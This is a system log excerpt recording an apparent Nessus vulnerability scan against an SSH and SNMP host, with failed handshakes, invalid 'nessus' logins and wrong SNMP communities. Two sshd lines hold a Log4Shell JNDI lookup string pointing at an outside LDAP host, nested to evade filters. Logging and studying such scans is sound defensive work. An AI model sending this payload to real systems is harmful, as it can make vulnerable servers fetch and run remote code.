+2026-02-06T05:17:11+00:00 77r2288-mws-02 snmpd: (10.199.177.11) failed, wrong community
+2026-02-06T05:17:13+00:00 77r2288-mws-02 sshd[5462]: error: kex_exchange_identification: banner line contains invalid characters
+2026-02-06T05:17:17+00:00 77r2288-mws-02 sshd[5471]: error: kex_exchange_identification: read: Connection reset by peer
+2026-02-06T05:17:20+00:00 77r2288-mws-02 sshd[5502]: error: kex_exchange_identification: banner line contains invalid characters
+2026-02-06T05:17:20+00:00 77r2288-mws-02 sshd[5516]: error: kex_exchange_identification: banner line contains invalid characters
+2026-02-06T05:17:20+00:00 77r2288-mws-02 sshd[5526]: error: kex_exchange_identification: banner line contains invalid characters
+2026-02-06T05:17:22+00:00 77r2288-mws-02 sshd[5534]: error: kex_exchange_identification: read: Connection reset by peer
+2026-02-06T05:17:41+00:00 77r2288-mws-02 snmpd: (10.199.177.11) failed, wrong community
+2026-02-06T05:17:43+00:00 77r2288-mws-02 snmpd: (10.199.177.11) failed, wrong community
+2026-02-06T05:17:57+00:00 77r2288-mws-02 sshd[5643]: error: kex_exchange_identification: banner line contains invalid characters
+2026-02-06T05:17:57+00:00 77r2288-mws-02 sshd[5651]: error: kex_exchange_identification: banner line contains invalid characters
+2026-02-06T05:17:57+00:00 77r2288-mws-02 sshd[5659]: error: kex_exchange_identification: banner line contains invalid characters
+2026-02-06T05:17:58+00:00 77r2288-mws-02 sshd[5667]: Invalid user  from 10.199.177.11 port 34712
+2026-02-06T05:17:58+00:00 77r2288-mws-02 sshd[5667]: Connection reset by authenticating user  10.199.177.11 port 34712 [preauth]
+2026-02-06T05:17:58+00:00 77r2288-mws-02 sshd[5681]: error: Protocol major versions differ: 2 vs. 9
+2026-02-06T05:17:59+00:00 77r2288-mws-02 sshd[5695]: error: Protocol major versions differ: 2 vs. 1
+2026-02-06T05:18:01+00:00 77r2288-mws-02 sshd[5722]: error: Protocol major versions differ: 2 vs. 1
+2026-02-06T05:18:02+00:00 77r2288-mws-02 sshd[5742]: Connection reset by 10.199.177.11 port 34744 [preauth]
+2026-02-06T05:18:03+00:00 77r2288-mws-02 sshd[5756]: Connection reset by 10.199.177.11 port 34746 [preauth]
+2026-02-06T05:18:03+00:00 77r2288-mws-02 sshd[5757]: Unable to negotiate with 10.199.177.11 port 34754: no matching key exchange method found. Their offer: ${jndi:ldap://log4shell-ssh-I7Rd8DaCwLMRxWZGTBmH${lower:ten}.w.nessus.org/nessus} [preauth]
+2026-02-06T05:18:04+00:00 77r2288-mws-02 sshd[5777]: Disconnecting 10.199.177.11 port 43772: bad service request ${jndi:ldap://log4shell-ssh-I7Rd8DaCwLMRxWZGTBmH${lower:ten}.w.nessus.org/nessus [preauth]
+2026-02-06T05:18:04+00:00 77r2288-mws-02 sshd[5787]: Invalid user nessus from 10.199.177.11 port 43788
+2026-02-06T05:18:04+00:00 77r2288-mws-02 sshd[5787]: fatal: userauth_finish: Connection reset by peer [preauth]
+2026-02-06T05:18:04+00:00 77r2288-mws-02 sshd[5796]: Invalid user nessus from 10.199.177.11 port 43800
+2026-02-06T05:18:04+00:00 77r2288-mws-02 sshd[5796]: fatal: userauth_finish: Connection reset by peer [preauth]
+2026-02-06T05:18:05+00:00 77r2288-mws-02 sshd[5813]: Invalid user nessus from 10.199.177.11 port 43812
+2026-02-06T05:18:05+00:00 77r2288-mws-02 sshd[5813]: fatal: userauth_finish: Connection reset by peer [preauth]
+2026-02-06T05:18:05+00:00 77r2288-mws-02 sshd[5823]: Invalid user ${jndi from 10.199.177.11 port 43828
+2026-02-06T05:18:05+00:00 77r2288-mws-02 sshd[5823]: Failed password for ${jndi from 10.199.177.11 port 43828 ssh2
+2026-02-06T05:18:05+00:00 77r2288-mws-02 sshd[5823]: Connection reset by authenticating user ${jndi 10.199.177.11 port 43828 [preauth]
+2026-02-06T05:18:10+00:00 77r2288-mws-02 sshd[5853]: error: kex_exchange_identification: read: Connection reset by peer
+2026-02-06T05:26:25+00:00 77r2288-mws-02 sshd[7282]: Connection reset by 10.199.177.11 port 52060 [preauth]
+2026-02-06T05:26:25+00:00 77r2288-mws-02 sshd[7299]: dispatch_protocol_error: type 52 seq 4 [preauth]
+2026-02-06T05:26:25+00:00 77r2288-mws-02 sshd[7299]: dispatch_protocol_error: type 90 seq 5 [preauth]
+2026-02-06T05:26:25+00:00 77r2288-mws-02 sshd[7299]: Connection reset by 10.199.177.11 port 52080 [preauth]
+2026-02-06T05:26:29+00:00 77r2288-mws-02 sshd[7296]: padding error: need 25 block 8 mod 1 [preauth]
+2026-02-06T05:26:29+00:00 77r2288-mws-02 sshd[7296]: ssh_dispatch_run_fatal: Connection from 10.199.177.11 port 52064: message authentication code incorrect [preauth]
+2026-02-06T11:53:29+00:00 77r2288-mws-02 snmpd: (10.77.24.14) failed, wrong community
+2026-02-06T11:53:33+00:00 77r2288-mws-02 snmpd: (10.77.24.14) failed, wrong community
+2026-02-06T11:53:36+00:00 77r2288-mws-02 snmpd: (10.77.24.14) failed, wrong community
+2026-02-06T11:53:39+00:00 77r2288-mws-02 snmpd: (10.77.24.14) failed, wrong community
+2026-02-06T13:24:40+00:00 77r2288-mws-02 user: ipmi-user(2a02:5501:33:4:e72e:a50b:39a2:a401) logout successfully
